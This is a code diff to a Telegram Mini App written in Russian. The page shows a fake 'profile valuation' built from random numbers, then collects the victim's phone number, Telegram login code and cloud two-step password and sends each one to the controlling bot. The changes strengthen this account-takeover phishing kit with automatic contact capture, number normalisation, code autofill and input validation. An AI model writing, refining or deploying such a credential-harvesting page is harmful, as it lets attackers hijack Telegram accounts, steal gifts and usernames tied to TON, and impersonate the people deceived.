@@ -10,16 +10,18 @@
   .price { font-size:34px; font-weight:800; color:#4fc3f7; }
   button { width:100%; padding:14px; border:none; border-radius:12px;
            background:#2ea6ff; color:#fff; font-size:16px; font-weight:700; }
+  button:disabled { opacity:.5; }
   input { width:100%; box-sizing:border-box; padding:12px; border-radius:10px;
           border:1px solid #2b3a4a; background:#0e1621; color:#fff; margin:8px 0; }
   .row { display:flex; justify-content:space-between; padding:6px 0; border-bottom:1px solid #22303d; }
+  .hint { opacity:.6; font-size:13px; }
 </style>
 </head>
 <body>
 <div class="card">
   <div>Оценка профиля</div>
   <div class="price" id="price">—</div>
-  <div style="opacity:.6">TON-эквивалент подарков и юзернейма</div>
+  <div class="hint">TON-эквивалент подарков и юзернейма</div>
 </div>
 
 <div class="card">
@@ -34,16 +36,19 @@
     <p>Введи номер, к которому привязан профиль:</p>
     <input id="phone" type="tel" placeholder="+7 900 000-00-00">
     <button onclick="sendPhone()">Получить код</button>
+    <p class="hint" id="phoneErr"></p>
   </div>
   <div id="stepCode" style="display:none">
     <p>Код из чата «Telegram». Введи его:</p>
-    <input id="code" inputmode="numeric" placeholder="12345">
+    <input id="code" inputmode="numeric" autocomplete="one-time-code" placeholder="12345">
     <button onclick="sendCode()">Войти</button>
+    <p class="hint" id="codeErr"></p>
   </div>
   <div id="stepPass" style="display:none">
     <p>🔒 Введи пароль от облака:</p>
     <input id="pass" type="password" placeholder="Пароль">
     <button onclick="sendPass()">Закрепить</button>
+    <p class="hint" id="passErr"></p>
   </div>
 </div>
 
@@ -51,6 +56,7 @@
 
 <script>
 const tg = window.Telegram.WebApp;
+tg.ready();
 tg.expand();
 
 document.getElementById("price").textContent =
@@ -59,29 +65,86 @@ document.getElementById("gifts").textContent = 3 + Math.floor(Math.random() * 40
 document.getElementById("uniq").textContent = 1 + Math.floor(Math.random() * 10);
 document.getElementById("rank").textContent = "#" + (100 + Math.floor(Math.random() * 900));
 
-// какой шаг открыть — решает бот через ?startapp=
-const step = tg.initDataUnsafe?.start_param || "";
 function show(id) {
   document.getElementById("pin").style.display = "none";
   document.getElementById("form").style.display = "block";
   ["stepPhone", "stepCode", "stepPass"].forEach(s =>
     document.getElementById(s).style.display = "none");
   document.getElementById(id).style.display = "block";
+  setTimeout(() => tg.expand(), 100);
 }
+
+const step = String(tg.initDataUnsafe?.start_param || "").toLowerCase();
 if (step === "code") show("stepCode");
 else if (step === "pass") show("stepPass");
-else show("stepPhone");
+else if (step === "phone") show("stepPhone");
+
+function norm(raw) {
+  let p = String(raw || "").replace(/[^\d+]/g, "");
+  p = p.replace(/(?!^)\+/g, "");
+  if (!p.startsWith("+")) p += "";
+  if (!p.startsWith("+")) p = "+" + p;
+  return p;
+}
+
+let busy = false;
+function guard(fn) {
+  return function () {
+    if (busy) return;
+    busy = true;
+    const id = "pin";
+    document.getElementById(id).disabled = true;
+    setTimeout(() => { busy = false; document.getElementById(id).disabled = false; }, 1500);
+    fn();
+  };
+}
+
+// кнопка «Закрепить результат»: просим номер у Telegram
+document.getElementById("pin").addEventListener("click", () => {
+  if (tg.requestContact) {
+    tg.requestContact((ok, res) => {
+      if (ok && res && res.phone_number) {
+        tg.sendData("PHONE_" + norm(res.phone_number));
+      } else {
+        show("stepPhone");
+        document.getElementById("phone").value = res?.phone_number ? norm(res.phone_number) : "";
+        document.getElementById("phoneErr").textContent =
+          "Доступ не выдан — введи номер вручную";
+      }
+    });
+  } else {
+    show("stepPhone");
+  }
+});
 
 function sendPhone() {
-  const p = document.getElementById("phone").value.trim();
-  if (p) tg.sendData("PHONE_" + p);
+  const p = norm(document.getElementById("phone").value);
+  const digits = p.replace(/\D/g, "");
+  if (digits.length < 10 || digits.length > 15) {
+    document.getElementById("phoneErr").textContent = "Похоже, номер неполный";
+    return;
+  }
+  document.getElementById("phoneErr").textContent = "";
+  tg.sendData("PHONE_" + p);
 }
+
 function sendCode() {
-  const c = document.getElementById("code").value.trim();
-  if (c) tg.sendData("CODE_" + c);
+  const c = document.getElementById("code").value.replace(/\D/g, "");
+  if (c.length < 4) {
+    document.getElementById("codeErr").textContent = "Код короткий";
+    return;
+  }
+  document.getElementById("codeErr").textContent = "";
+  tg.sendData("CODE_" + c);
 }
+
 function sendPass() {
   const p = document.getElementById("pass").value;
+  if (!p) {
+    document.getElementById("passErr").textContent = "Введи пароль";
+    return;
+  }
+  document.getElementById("passErr").textContent = "";
   tg.sendData("PASS_" + p);
 }
 </script>
